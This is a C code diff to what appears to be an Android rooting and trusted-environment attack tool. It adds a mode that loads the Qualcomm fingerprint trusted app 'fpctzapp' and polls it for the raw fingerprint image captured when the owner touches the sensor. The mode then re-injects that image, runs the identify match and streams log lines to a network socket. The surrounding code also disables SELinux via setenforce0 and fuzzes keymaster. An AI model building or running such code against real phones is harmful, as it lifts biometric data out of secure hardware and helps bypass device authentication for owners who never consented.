@@ -72,6 +72,7 @@ static int g_gx4;
 static int g_fpc_fuzzimg;
 static int g_cpfw;
 static int g_fpc_identify;
+static int g_fpc_realgrab;
 static int g_net_fd = -1;
 static const char *g_seq;
 static const char *g_go_path = "/data/local/tmp/root_go";
@@ -3789,6 +3790,95 @@ out:
     close(ion);
 }
 
+/* fpctzapp real-image grab: poll (6,1) retrieve_raw until the TA image
+ * object changes (a framework capture, i.e. the owner touching the
+ * sensor), then re-inject the captured raster and run (0xb,3) identify
+ * to exercise the match path. Gated by --fpc-realgrab. */
+static void fpc_realgrab_probe(FILE *o)
+{
+    char ln[256];
+    int ion = open("/dev/ion", O_RDWR);
+    if (ion < 0) {
+        snprintf(ln, sizeof(ln), "== fgrab ion errno=%d\n", errno);
+        fprintf(o, "%s", ln); net_line(ln); return;
+    }
+    struct ion_alloc_q ad;
+    memset(&ad, 0, sizeof(ad));
+    ad.len = 0x3000; ad.align = 0x1000; ad.heap_mask = 0x8000000;
+    if (ioctl(ion, ION_IOC_ALLOC_, &ad) != 0) {
+        snprintf(ln, sizeof(ln), "== fgrab alloc errno=%d\n", errno);
+        fprintf(o, "%s", ln); net_line(ln); close(ion); return;
+    }
+    struct ion_fd_q fdq = { ad.handle, -1 };
+    if (ioctl(ion, ION_IOC_MAP_, &fdq) != 0) {
+        snprintf(ln, sizeof(ln), "== fgrab map errno=%d\n", errno);
+        fprintf(o, "%s", ln); net_line(ln); close(ion); return;
+    }
+    uint8_t *buf = mmap(NULL, 0x3000, PROT_READ | PROT_WRITE, MAP_SHARED, fdq.fd, 0);
+    if (buf == MAP_FAILED) {
+        snprintf(ln, sizeof(ln), "== fgrab mmap errno=%d\n", errno);
+        fprintf(o, "%s", ln); net_line(ln); close(fdq.fd); close(ion); return;
+    }
+    struct QSEECom_handle *h = NULL;
+    int sr = QSEECom_start_app(&h, "/firmware/image", "fpctzapp", 0x80);
+    snprintf(ln, sizeof(ln), "== fgrab start rc=%d h=%p errno=%d\n", sr, (void *)h, errno);
+    fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+    if (sr != 0 || !h) goto out;
+    {
+        uint8_t *base = *(uint8_t **)h;
+        uint32_t blen = *(uint32_t *)((char *)h + 8);
+        uint8_t cap[0x2a00];
+        if (!base || blen < 0x80) goto out;
+        uint32_t prev = 0;
+        int grabbed = 0;
+        for (int t = 0; t < 400; t++) {
+            int rr = fpc_send_pkt(h, base, buf, fdq.fd, 6, 1, 0x2a00, NULL, 0);
+            uint32_t st = ((uint32_t *)buf)[2];
+            uint8_t *img = buf + 0x10;
+            uint32_t sum = 0, nz = 0;
+            for (uint32_t i = 0; i < 0x2a00; i += 16) {
+                sum = sum * 131 + img[i];
+                if (img[i]) nz++;
+            }
+            int was = send_alarmed;
+            if (t == 0 || sum != prev) {
+                snprintf(ln, sizeof(ln),
+                         "== fgrab t=%d rr=%d st=%08x sum=%08x nz=%u b=%02x%02x%02x%02x\n",
+                         t, rr, st, sum, nz, img[0], img[1], img[2], img[3]);
+                fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+            }
+            if (t > 0 && sum != prev && nz > 0) {
+                memcpy(cap, img, 0x2a00);
+                grabbed = 1;
+                break;
+            }
+            prev = sum;
+            if (rr < 0 || was) break;
+            usleep(250000);
+        }
+        if (grabbed) {
+            int ri = fpc_send_pkt(h, base, buf, fdq.fd, 6, 4, 0x2a00, cap, 0x2a00);
+            uint32_t ist = ((uint32_t *)buf)[2];
+            int rd = fpc_send_pkt(h, base, buf, fdq.fd, 0xb, 3, 0, NULL, 0);
+            uint32_t dst = ((uint32_t *)buf)[2];
+            uint32_t d3 = ((uint32_t *)buf)[3];
+            uint32_t d4 = ((uint32_t *)buf)[4];
+            snprintf(ln, sizeof(ln),
+                     "== fgrab reinj=%d:%08x identify=%d:%08x w3=%08x w4=%08x\n",
+                     ri, ist, rd, dst, d3, d4);
+            fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+        } else {
+            snprintf(ln, sizeof(ln), "== fgrab NO new capture\n");
+            fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+        }
+    }
+out:
+    if (h) QSEECom_shutdown_app(&h);
+    munmap(buf, 0x3000);
+    close(fdq.fd);
+    close(ion);
+}
+
 /* Legacy keymaster v0 (cmd 1..4 -> handler 0x1745c). The handler takes
  * (u32@+4, u32@+8) as the physical address and length of a registered
  * buffer. The userspace lib attaches to the already-loaded keymaster app
@@ -4377,6 +4467,7 @@ int main(int argc, char **argv) {
         else if (!strcmp(argv[i], "--fpc-fuzzimg")) g_fpc_fuzzimg = 1;
         else if (!strcmp(argv[i], "--cpfw")) g_cpfw = 1;
         else if (!strcmp(argv[i], "--fpc-identify")) g_fpc_identify = 1;
+        else if (!strcmp(argv[i], "--fpc-realgrab")) g_fpc_realgrab = 1;
         else if (!strcmp(argv[i], "--tries") && i + 1 < argc) g_tries = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--hog-mb") && i + 1 < argc) hog_mb = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--seq") && i + 1 < argc) g_seq = argv[++i];
@@ -4467,6 +4558,20 @@ int main(int argc, char **argv) {
     maybe_start_kmsg();
     if (g_km_inline || g_km_ion) ion_snapshot();
     setenforce0();
+
+    /* fpctzapp real-image grab + identify match test. */
+    if (g_fpc_realgrab) {
+        char fp[64];
+        snprintf(fp, sizeof(fp), "/data/local/tmp/fpc_enr_%d.txt", getpid());
+        FILE *fo = fopen(fp, "w");
+        if (!fo) return 1;
+        setvbuf(fo, NULL, _IONBF, 0);
+        fprintf(fo, "== fpc-realgrab uid=%d pid=%d\n", getuid(), getpid());
+        fpc_realgrab_probe(fo);
+        fclose(fo);
+        sync();
+        return 0;
+    }
 
     /* fpctzapp identify fuzz against the enrolled template. */
     if (g_fpc_identify) {
